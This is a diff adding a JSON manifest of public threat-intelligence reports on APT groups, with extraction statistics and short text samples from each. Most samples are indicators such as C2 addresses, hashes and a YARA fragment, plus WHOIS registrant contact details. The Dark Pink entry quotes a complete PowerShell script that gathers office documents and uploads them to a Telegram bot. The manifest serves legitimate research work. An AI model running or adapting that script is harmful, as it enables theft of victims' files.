@@ -1,0 +1,582 @@
+[
+  {
+    "filename": "Mandiant_APT1_Report.pdf",
+    "title": "Apt1 Exposing One Of China's Cyber Espionage Units",
+    "source": "Mandiant",
+    "pinned_sha256": true,
+    "pages": 76,
+    "paragraphs": 839,
+    "sentences": 1367,
+    "chars": 142653,
+    "seconds": 0.67,
+    "noise_markers_in_extracted_text": 0,
+    "samples": {
+      "first": [
+        "APT1",
+        "Exposing One of China\u2019s Cyber Espionage Units",
+        "\u201c"
+      ],
+      "middle": [
+        "\u00bb\u00bb Display the victim\u2019s network configuration information",
+        "\u00bb\u00bb List the services that have started on the victim system",
+        "\u00bb\u00bb List currently running processes"
+      ],
+      "last": [
+        "This appendix is digital and can be found at http://www.mandiant.com/apt1.",
+        "It includes a compilation of videos showing actual attacker sessions and their intrusion activities."
+      ]
+    },
+    "group": "evaluation"
+  },
+  {
+    "filename": "unveilingthemask_v1.0.pdf",
+    "title": "Unveiling Careto - The Masked Apt",
+    "source": "Kaspersky",
+    "pinned_sha256": true,
+    "pages": 65,
+    "paragraphs": 421,
+    "sentences": 760,
+    "chars": 83289,
+    "seconds": 0.18,
+    "noise_markers_in_extracted_text": 0,
+    "samples": {
+      "first": [
+        "\uf075 Unveiling \u201cCareto\u201d - The Masked APT Version 1.0 February 2014",
+        "Contact information For any inquires please contact intelreports@kaspersky.com",
+        "1."
+      ],
+      "middle": [
+        "hxxps://223.25.232.161/cgi-bin/commcgi.cgi Singapore, \u201cSg 8 To Sg\u201d",
+        "hxxps://oco-231-ms.xns01.com/cgi- bin/commcgi.cgi",
+        "223.25.232.161 Singapore, \u201cSg 8 To Sg\u201d"
+      ],
+      "last": [
+        "Registrant Country: SE Registrant Phone: +46.318831056 Registrant Phone Ext: Registrant Fax: +46.318831056 Registrant Email: anne30@vfemail.net Registry Admin ID: DI_6819375",
+        "Domain Name: linkconf[dot]net Registry Domain ID: 1710052877_DOMAIN_NET-VRSN Registrar WHOIS Server: whois.gandi.net Registrar URL: http://www.gandi.net Updated Date: 2013-10-23T18:46:03Z Creation Date: 2012-03-30T12:12:52Z Registrar Registration Expiration Date: 2017-03-30T12:12:52Z Registrar: GANDI SAS Registrar IANA ID: 81 Registrar Abuse Contact Email: abuse@support.gandi.net Registrar Abuse Contact Phone: +33.170377661 Domain Status: clientTransferProhibited Registry Registrant ID: Registrant Name: JOAQUIM COSTA Registrant Organization: Registrant Street: Rua do Carmo 26 Registrant City: Braga Registrant State/Province: Registrant Postal Code: 4700-309 Registrant Country: PT Registrant Phone: +351.253204804 Registrant Email: 531becdfa3836a9be267950583190dbc- 1471114@contact.gandi.net"
+      ]
+    },
+    "group": "evaluation"
+  },
+  {
+    "filename": "waterbug-attack-group.pdf",
+    "title": "The Waterbug Attack Group",
+    "source": "Symantec",
+    "pinned_sha256": true,
+    "pages": 44,
+    "paragraphs": 735,
+    "sentences": 895,
+    "chars": 79832,
+    "seconds": 0.12,
+    "noise_markers_in_extracted_text": 0,
+    "samples": {
+      "first": [
+        "SECURITY RESPONSE",
+        "The Waterbug attack group",
+        "Security Response \ufeff"
+      ],
+      "middle": [
+        "B9 00 4D 5A 90 00 03 00 00 00 82 04} $code4 = {55 89 E5 5D C3 55 89 E5 83 EC 18 8B 45 08 85 C0}",
+        "condition: $mz at 0 and (($code1 or $code2) or ($code3 and $code4)) }",
+        "Trojan.Turla dropper"
+      ],
+      "last": [
+        "Documentation may include technical or other inaccuracies or typographical errors.",
+        "Symantec reserves the right to make changes without prior notice."
+      ]
+    },
+    "group": "evaluation"
+  },
+  {
+    "filename": "Kaspersky_BlackEnergy-APT-Attacks-in-Ukraine-employ-spearphishing-with-Word-documents(Jan-28-16).pdf",
+    "title": "BlackEnergy APT Attacks in Ukraine employ spearphishing with Word documents",
+    "source": "Kaspersky",
+    "pinned_sha256": true,
+    "pages": 9,
+    "paragraphs": 195,
+    "sentences": 233,
+    "chars": 9664,
+    "seconds": 0.03,
+    "noise_markers_in_extracted_text": 0,
+    "samples": {
+      "first": [
+        "BlackEnergy APT Attacks in Ukraine employ spearphishing with Word documents",
+        "By GReAT on January 28, 2016.",
+        "11:01 am"
+      ],
+      "middle": [
+        "It\u00a0then\u00a0proceeds\u00a0to\u00a0run\u00a0it,\u00a0using\u00a0rundll32:",
+        "rundll32.exe\u00a0\u201c%LOCALAPPDATA%\\FONTCACHE.DAT\u201d,#1",
+        "To\u00a0ensure\u00a0execution\u00a0on\u00a0every\u00a0system\u00a0startup,\u00a0the\u00a0dropper"
+      ],
+      "last": [
+        "compilers\u00a0in\u00a0Word\u00a0macros.",
+        "Reply"
+      ]
+    },
+    "group": "evaluation"
+  },
+  {
+    "filename": "FireEye_APT28-Center-of-Storm(01-11-2017).pdf",
+    "title": "At the Center of the Storm: Russia's APT28 Strategically Evolves its Cyber Operations",
+    "source": "FireEye",
+    "pinned_sha256": true,
+    "pages": 15,
+    "paragraphs": 235,
+    "sentences": 475,
+    "chars": 27317,
+    "seconds": 0.08,
+    "noise_markers_in_extracted_text": 0,
+    "samples": {
+      "first": [
+        "FIREEYE iSIGHT INTELLIGENCE",
+        "APT28: AT THE CENTER OF THE STORM",
+        "RUSSIA STRATEGICALLY EVOLVES ITS CYBER OPERATIONS"
+      ],
+      "middle": [
+        "In tweets to international journalists and Twitter accounts that disseminate hacktivist and information security news, \u201cFancy Bears\u2019 Hack Team\u201d claims to have \u201cproof of American athletes taking doping.\u201d34",
+        "Claiming to support \u201cfair play and clean sport,\u201d Fancy Bears\u2019 Hack team calls TUEs \u201clicenses for doping.\u201d37",
+        "Based on this timeline of leak and threatened leak activity, as well as strikingly similar characteristics and distribution methods shared between @anpoland and \u201cFancy Bears\u2019 Hack Team,\u201d the same operators are highly likely behind the two personas."
+      ],
+      "last": [
+        "All other brands, products, or service names are or may be trademarks or service marks of their respective owners.",
+        "GRAF-60."
+      ]
+    },
+    "group": "evaluation"
+  },
+  {
+    "filename": "Fireeye_rpt_APT37(02-20-2018).pdf",
+    "title": "APT37 (Reaper): The Overlooked North Korean Actor",
+    "source": "FireEye",
+    "pinned_sha256": true,
+    "pages": 9,
+    "paragraphs": 173,
+    "sentences": 258,
+    "chars": 20851,
+    "seconds": 0.08,
+    "noise_markers_in_extracted_text": 0,
+    "samples": {
+      "first": [
+        "APT37 (REAPER)",
+        "The Overlooked North Korean Actor",
+        "PY"
+      ],
+      "middle": [
+        "This is consistent with media reporting of extremely long hours for North Korean workers.",
+        "We assess with high confidence that APT37 acts in support of the North Korean government and is primarily based in North Korea.",
+        "This assessment is based on multiple factors, including APT37\u2019s targeting profile, insight into the group\u2019s malware development and probable links to a North Korean individual believed to be the developer of several of APT37\u2019s proprietary malware families:"
+      ],
+      "last": [
+        "SP.APT37.EN-US.22018",
+        "www.FireEye.com"
+      ]
+    },
+    "group": "evaluation"
+  },
+  {
+    "filename": "CiscoTalos_SeaTurtle-DNS-hijacking-April(04-17-2019).pdf",
+    "title": "DNS Hijacking Abuses Trust In Core Internet Service",
+    "source": "Cisco",
+    "pinned_sha256": true,
+    "pages": 13,
+    "paragraphs": 112,
+    "sentences": 211,
+    "chars": 22635,
+    "seconds": 0.03,
+    "noise_markers_in_extracted_text": 0,
+    "samples": {
+      "first": [
+        "DNS Hijacking Abuses Trust In Core Internet Service",
+        "blog.talosintelligence.com/2019/04/seaturtle.html",
+        "Authors: Danny Adamitis, David Maynor, Warren Mercer, Matthew Olney and Paul Rascagneres."
+      ],
+      "middle": [
+        "Once the threat actors appeared to have access to the network, they stole the organization's SSL certificate.",
+        "The attackers would then use the certificate on actor-controlled servers to perform additional MitM operations to harvest additional credentials.",
+        "This allowed the actors to expand their access into the targeted organization's network."
+      ],
+      "last": [
+        "ns1[.]lcjcomputing[.]com January 2019 95.179.150.101",
+        "ns2[.]lcjcomputing[.]com January 2019 95.179.150.101"
+      ]
+    },
+    "group": "evaluation"
+  },
+  {
+    "filename": "ESET_Lazarus-supply-chain-attack-SouthKorea(11-16-2020).pdf",
+    "title": "Lazarus supply-chain attack in South Korea",
+    "source": "ESET",
+    "pinned_sha256": true,
+    "pages": 14,
+    "paragraphs": 168,
+    "sentences": 262,
+    "chars": 22683,
+    "seconds": 0.04,
+    "noise_markers_in_extracted_text": 3,
+    "samples": {
+      "first": [
+        "Lazarus supply-chain attack in South Korea",
+        "welivesecurity.com/2020/11/16/lazarus-supply-chain-attack-south-korea",
+        "ESET telemetry data recently led our researchers to discover attempts to deploy Lazarus malware via a supply-chain attack in South Korea."
+      ],
+      "middle": [
+        "LFSR Malware code Official A5/1",
+        "Length: 19 Length: 19",
+        "Constants: 13, 16, 17, 18 Constants: 13, 16, 17, 18"
+      ],
+      "last": [
+        "T1573.001 Encrypted Channel: Symmetric Cryptography",
+        "Exfiltration T1041 Exfiltration Over C2 Channel The Lazarus malware exfiltrates data over the C&C channel."
+      ]
+    },
+    "group": "evaluation"
+  },
+  {
+    "filename": "Kaspersky-LuminousMothAPT-Sweeping-attackspdf(07-14-2021).pdf",
+    "title": "LuminousMoth APT: Sweeping attacks for the chosen few",
+    "source": "Kaspersky",
+    "pinned_sha256": true,
+    "pages": 14,
+    "paragraphs": 131,
+    "sentences": 210,
+    "chars": 22438,
+    "seconds": 0.02,
+    "noise_markers_in_extracted_text": 0,
+    "samples": {
+      "first": [
+        "LuminousMoth APT: Sweeping attacks for the chosen few",
+        "securelist.com/apt-luminousmoth/103332",
+        "APT actors are known for the frequently targeted nature of their attacks."
+      ],
+      "middle": [
+        "The method used to send the archive makes use of a statically linked CURL library, which sets the parameters specified below when conducting the transaction to the server.",
+        "The address of the C2 is",
+        "taken from the zAutoUpdate parameter."
+      ],
+      "last": [
+        "mmtimes[.]org 7daydai1y[.]com irrawddy[.]com",
+        "LuminousMoth APT: Sweeping attacks for the chosen few"
+      ]
+    },
+    "group": "evaluation"
+  },
+  {
+    "filename": "TrendMicro_earth-baku-indo-pacific-countries(08-24-2021).pdf",
+    "title": "APT41 Resurfaces as Earth Baku With New Cyberespionage Campaign",
+    "source": "Trend Micro",
+    "pinned_sha256": true,
+    "pages": 55,
+    "paragraphs": 946,
+    "sentences": 1202,
+    "chars": 57497,
+    "seconds": 0.16,
+    "noise_markers_in_extracted_text": 0,
+    "samples": {
+      "first": [
+        "Earth Baku",
+        "An APT Group Targeting Indo-Pacific Countries",
+        "With New Stealth Loaders and Backdoor"
+      ],
+      "middle": [
+        "9.",
+        "If the message is sent in TCP, add the size of the message data on top of the message data.",
+        "Payload chunk"
+      ],
+      "last": [
+        "Trend Micro, the Trend Micro t-ball logo, Trend Micro Smart Protection Network, Trend Micro XDR, and Trend Micro Managed XDR are trademarks or registered trademarks of Trend Micro, Incorporated.",
+        "All other product or company names may be trademarks or registered trademarks of their owners."
+      ]
+    },
+    "group": "evaluation"
+  },
+  {
+    "filename": "MalwareBytes_NorthKoreas-Lazarus-APT-Windows-Update-GitHub(01-27-2022).pdf",
+    "title": "North Korea's Lazarus APT leverages Windows Update client, GitHub in latest campaign",
+    "source": "MalwareBytes",
+    "pinned_sha256": true,
+    "pages": 16,
+    "paragraphs": 68,
+    "sentences": 130,
+    "chars": 14571,
+    "seconds": 0.02,
+    "noise_markers_in_extracted_text": 0,
+    "samples": {
+      "first": [
+        "North Korea\u2019s Lazarus APT leverages Windows Update client, GitHub in latest campaign",
+        "blog.malwarebytes.com/threat-intelligence/2022/01/north-koreas-lazarus-apt-leverages-windows-update-client-github-in-latest- campaign",
+        "Threat Intelligence Team January 27, 2022"
+      ],
+      "middle": [
+        "wuaueng.dll \u2013 This is one of the most important DLLs in the attack chain.",
+        "This malicious DLL is signed with a certificate which seems to belong to \u201cSAMOYAJ LIMITED\u201d, Till 20 January 2022, the DLL had (0/65) AV detections and presently only 5/65 detect it as malicious.",
+        "This DLL has embedded inside another DLL which contains the core module (core_module.dll) of this malware responsible for communicating with the Command and Control (C2) server."
+      ],
+      "last": [
+        "core_module.dll c677a79b853d3858f8c8b86ccd8c76ebbd1508cc9550f1da2d30be491625b744",
+        "GetBaseInfo.dll 5098ec21c88e14d9039d232106560b3c87487b51b40d6fef28254c37e4865182"
+      ]
+    },
+    "group": "evaluation"
+  },
+  {
+    "filename": "AhnLab_Analysis-Report-of-Kimsuky-Group(01-05-2022).pdf",
+    "title": "Kimsuky Group's APT Attacks (AppleSeed, PebbleDash)",
+    "source": "Ahnlab",
+    "pinned_sha256": true,
+    "pages": 88,
+    "paragraphs": 658,
+    "sentences": 1135,
+    "chars": 114077,
+    "seconds": 0.25,
+    "noise_markers_in_extracted_text": 0,
+    "samples": {
+      "first": [
+        "AhnLab Cyber Threat Intelligence Report",
+        "TLP: AMBER TLP: GREEN",
+        "Analysis Report of"
+      ],
+      "middle": [
+        "This means that the malware can receive commands from the C&C server to communicate several hours later.",
+        "The settings data for the +0x5C offset is the 0x4 byte random data that was found earlier.",
+        "As it is used to communicate with the C&C server, it is presumably used as a unique identifier."
+      ],
+      "last": [
+        "Tel: +82 -31-722-8000   |   Purchase Inquiry: global.sales@ahnlab.com   |   Fax: +82-31-722-8901",
+        "www.ahnlab.com"
+      ]
+    },
+    "group": "evaluation"
+  },
+  {
+    "filename": "Checkpoint_BlindEagle-Targeting-Ecuador-Sharpened-Tools(01-05-2023).pdf",
+    "title": "BlindEagle Targeting Ecuador With Sharpened Tools",
+    "source": "checkpoint",
+    "pinned_sha256": true,
+    "pages": 8,
+    "paragraphs": 129,
+    "sentences": 158,
+    "chars": 13842,
+    "seconds": 0.03,
+    "noise_markers_in_extracted_text": 0,
+    "samples": {
+      "first": [
+        "BlindEagle Targeting Ecuador With Sharpened Tools",
+        "research.checkpoint.com/2023/blindeagle-targeting-ecuador-with-sharpened-tools",
+        "Research by:\u00a0Marc\u00a0 Salinas Fernandez."
+      ],
+      "middle": [
+        "The above Powershell checks the system version and downloads the appropriate additional Powershell.",
+        "This additional OS-specific Powershell checks for installed AV tools and behaves differently based on its findings.",
+        "The main difference between each next stage consists in different pieces of code that will try to disable the security solution (for example Windows Defender), but in all cases, regardless of the type of security solution installed on the computer, the next stagewill download a version of python suitable for the target OS and install it:"
+      ],
+      "last": [
+        "ac1ea54f35fe9107af1aef370e4de4dc504c8523ddaae10d95beae5a3bf67716",
+        "GO UP BACK TO ALL POSTS"
+      ]
+    },
+    "group": "evaluation"
+  },
+  {
+    "filename": "ESET_WinorDLL64-Lazarus-arsenal(02-23-2023).pdf",
+    "title": "WinorDLL64: A backdoor from the vast Lazarus arsenal?",
+    "source": "ESET",
+    "pinned_sha256": true,
+    "pages": 11,
+    "paragraphs": 134,
+    "sentences": 175,
+    "chars": 14801,
+    "seconds": 0.03,
+    "noise_markers_in_extracted_text": 0,
+    "samples": {
+      "first": [
+        "WinorDLL64: A backdoor from the vast Lazarus arsenal?",
+        "welivesecurity.com/2023/02/23/winordll64-backdoor-vast-lazarus-arsenal",
+        "February 23, 2023"
+      ],
+      "middle": [
+        "We highlight only significant changes in the modified category.",
+        "WinorDLL64 instructs the PowerShell interpreter to run unrestricted and to read commands from standard input.",
+        "Afterwards, the backdoor passes the specified command to the interpreter and sends the output to the operator."
+      ],
+      "last": [
+        "Impact T1531 Account Access Removal",
+        "23 Feb 2023 - 11:30AM"
+      ]
+    },
+    "group": "evaluation"
+  },
+  {
+    "filename": "Trendmicro_New-APT34-Malware-Targets-MiddleEast(02-02-2023).pdf",
+    "title": "New APT34 Malware Targets The Middle East",
+    "source": "Trend Micro",
+    "pinned_sha256": true,
+    "pages": 12,
+    "paragraphs": 63,
+    "sentences": 113,
+    "chars": 13922,
+    "seconds": 0.03,
+    "noise_markers_in_extracted_text": 0,
+    "samples": {
+      "first": [
+        "New APT34 Malware Targets The Middle East",
+        "trendmicro.com/en_us/research/23/b/new-apt34-malware-targets-the-middle-east.html",
+        "February 2, 2023"
+      ],
+      "middle": [
+        "Domain: The internal active directory (AD) domain name related to the targeted government entity in the Middle East.",
+        "However, the malware also supports for the modification of old passwords to new ones, which are sent through the registered DLL password filter.",
+        "The malware proceeds to initialize an ExchangeService object in the first step and supplies the stolen credentials as WebCredentials to interface with the victim mail server in the second step."
+      ],
+      "last": [
+        "Jaqueline[.]Herrera@proton[.]me Ciara[.]Stoneburner@proton[.]me marsha[.]fischer556@gmail[.]com Kathryn[.]Firkins@proton[.]me Susan[.]potts454@proton[.]me Earl[.]butler945@gmail[.]com",
+        "Additional insights provided by AbdelRahman Yasser."
+      ]
+    },
+    "group": "evaluation"
+  },
+  {
+    "filename": "Cyble_OperationShadowCat-Targeting-Indian-Political-Observers(07-24-2024).pdf",
+    "title": "Operation ShadowCat: Targeting Indian Political Observers via a Stealthy RAT",
+    "source": "cyble",
+    "pinned_sha256": true,
+    "pages": 15,
+    "paragraphs": 188,
+    "sentences": 250,
+    "chars": 18854,
+    "seconds": 0.04,
+    "noise_markers_in_extracted_text": 0,
+    "samples": {
+      "first": [
+        "Operation ShadowCat: Targeting Indian Political Observers via a Stealthy RAT",
+        "cyble.com/blog/operation-shadowcat-targeting-indian-political-observers-via-a-stealthy-rat",
+        "July 24, 2024"
+      ],
+      "middle": [
+        "discover/walker Traverse directories to collect information about files and directories.",
+        "filesys/append Appends data to a file.",
+        "filesys/create Creates a new file."
+      ],
+      "last": [
+        "References:",
+        "https://www.linkedin.com/pulse/malware-w-skr%C3%B3cie-lnk-ireneusz-tarnowski"
+      ]
+    },
+    "group": "development"
+  },
+  {
+    "filename": "CISA_AA22-011A_TLP-WHITE_01-10-22_v1(01-11-2022).pdf",
+    "title": "Understanding and Mitigating Russian State-Sponsored Cyber Threats to U.S. Critical Infrastructure",
+    "source": "cisa",
+    "pinned_sha256": true,
+    "pages": 12,
+    "paragraphs": 156,
+    "sentences": 246,
+    "chars": 28555,
+    "seconds": 0.05,
+    "noise_markers_in_extracted_text": 0,
+    "samples": {
+      "first": [
+        "Co-Authored by: TLP:WHITE",
+        "Product ID: AA22-011A",
+        "January 11, 2022"
+      ],
+      "middle": [
+        "Note: implementing this detection opportunity can result in false positives if legitimate users apply VPN solutions before connecting into networks. \uf0a7 Look for processes and program execution command-line arguments that may indicate credential dumping, especially attempts to access or copy the ntds.dit file from a domain controller. \uf0a7 Look for suspicious privileged account use after resetting passwords or applying user account mitigations.",
+        "\uf0a7 Look for unusual activity in typically dormant accounts. \uf0a7 Look for unusual user agent strings, such as strings not typically associated with normal user activity, which may indicate bot activity.",
+        "\u25cf For organizations with OT/ICS systems:"
+      ],
+      "last": [
+        "REFERENCES",
+        "[1] Joint NCSC-CISA UK Advisory: Further TTPs Associated with SVR Cyber Actors https://www.ncsc.gov.uk/news/joint-advisory-further-ttps-associated-with-svr-cyber-actors"
+      ]
+    },
+    "group": "development"
+  },
+  {
+    "filename": "Kaspersky_Transparent-Tribe-Evolution-analysis-part1(08-20-2020).pdf",
+    "title": "Transparent Tribe: Evolution analysis, part 1",
+    "source": "Kaspersky",
+    "pinned_sha256": true,
+    "pages": 17,
+    "paragraphs": 110,
+    "sentences": 177,
+    "chars": 18372,
+    "seconds": 0.03,
+    "noise_markers_in_extracted_text": 0,
+    "samples": {
+      "first": [
+        "Transparent Tribe: Evolution analysis, part 1",
+        "securelist.com/transparent-tribe-part-1/98127",
+        "Giampaolo Dedola"
+      ],
+      "middle": [
+        "The bot will display the messages using a standard message box.",
+        "Keylogger: Collects keyboard data.",
+        "The log includes the process name used by the victim, and keystrokes."
+      ],
+      "last": [
+        "64.188.25.206 \u2013 Crimson C2 173.212.192.229 \u2013 Crimson C2 45.77.246.69 \u2013 Crimson C2",
+        "newsbizupdates.net \u2013 Crimson C2 173.249.22.30 \u2013 Crimson C2 uronlinestores.net \u2013 Crimson C2"
+      ]
+    },
+    "group": "development"
+  },
+  {
+    "filename": "Kaspersky_Chafer-Remexi-Iran-diplomatic(01-30-2019).pdf",
+    "title": "Chafer used Remexi malware to spy on Iran-based foreign diplomatic entities",
+    "source": "Kaspersky",
+    "pinned_sha256": true,
+    "pages": 9,
+    "paragraphs": 122,
+    "sentences": 165,
+    "chars": 14167,
+    "seconds": 0.02,
+    "noise_markers_in_extracted_text": 0,
+    "samples": {
+      "first": [
+        "Chafer used Remexi malware to spy on Iran-based foreign diplomatic entities",
+        "securelist.com/chafer-used-remexi-malware/89538",
+        "By Denis Legezo"
+      ],
+      "middle": [
+        "maxUpFileSizeKByte Maximum size of file uploaded to C2",
+        "Servers http://108.61.189.174 Control server HTTP URL",
+        "ZipPass KtJvOXulgibfiHk Password for uploaded zip archives"
+      ],
+      "last": [
+        "HTTP requests template",
+        "http://<server_ip_from_config>/asp.asp?ui=<host_name>nrg-<adapter_info>-<user_name> And bitsadmin.exe task to external network resources, addressed by IP addresses"
+      ]
+    },
+    "group": "development"
+  },
+  {
+    "filename": "Group-ib_DarkPink(01-11-2023).pdf",
+    "title": "Dark Pink: New APT hitting Asia-Pacific, Europe that goes deeper and darker",
+    "source": "Group-ib",
+    "pinned_sha256": true,
+    "pages": 29,
+    "paragraphs": 169,
+    "sentences": 392,
+    "chars": 49301,
+    "seconds": 0.09,
+    "noise_markers_in_extracted_text": 0,
+    "samples": {
+      "first": [
+        "Dark Pink",
+        "group-ib.com/blog/dark-pink-apt",
+        "Acknowledgements"
+      ],
+      "middle": [
+        "They can be used to extract data such as passwords, history, logins, and cookies from web browsers.",
+        "The stealers themselves do not require any internet connection, as they save the result of the execution (stolen data) to files.",
+        "Both of the stealers can be downloaded from the threat actors\u2019 Github account automatically by commands issued by the malware."
+      ],
+      "last": [
+        "PowerShell script to exfiltrate documents from common network resource",
+        "$extentions = @('.doc','.docx','.xls','.xlsx','.ppt','.pptx','.pdf'); $file = \"$env:tmp\\\\documents_$((get-date).tostring('yyyyMMddHHmmss')).csv\" gdr -PsProvider FileSystem | Select Root | %{gci -Path $_.Root -Recurse -ErrorAction SilentlyContinue} | ?{$_.fullname -notmatch 'C:\\\\\\\\Program Files*|C:\\\\\\\\Windows*'} | ?{$extentions -contains $_.Extension} | select name, fullname, LastWriteTime, length | Export-Csv -Path $file -encoding unicode;$file; $ascii = [System.Text.Encoding]::ascii; Compress-Archive -Path $File -Destination \"$file.zip\" -Force; $file = \"$file.zip\" $chat_id=CHANGED $token=\"CHANGED\" Add-Type -AssemblyName System.Net.Http $form = new-object System.Net.Http.MultipartFormDataContent $form.Add($(New-Object System.Net.Http.StringContent $Chat_ID), 'chat_id') $Content = [System.IO.File]::ReadAllBytes($file) $byte = New-Object System.Net.Http.ByteArrayContent ($Content, 0, $Content.Length) $byte.Headers.Add('Content-Type','text/plain') $name = $ascii.getstring($ascii.getbytes(\"$($env:COMPUTERNAME)_$($file)\")) -replace ':|\\\\\\\\|\\\\?','_' $form.Add($byte, 'document', $name) $ms = new-object System.IO.MemoryStream $form.CopyToAsync($ms).Wait() irm -Method Post -Body $ms.ToArray() -Uri \"https://api.telegram.org/bot$token/sendDocument\" -ContentType $form.Headers.ContentType.ToString() rm $file -Force -Recurse"
+      ]
+    },
+    "group": "development"
+  }
+]
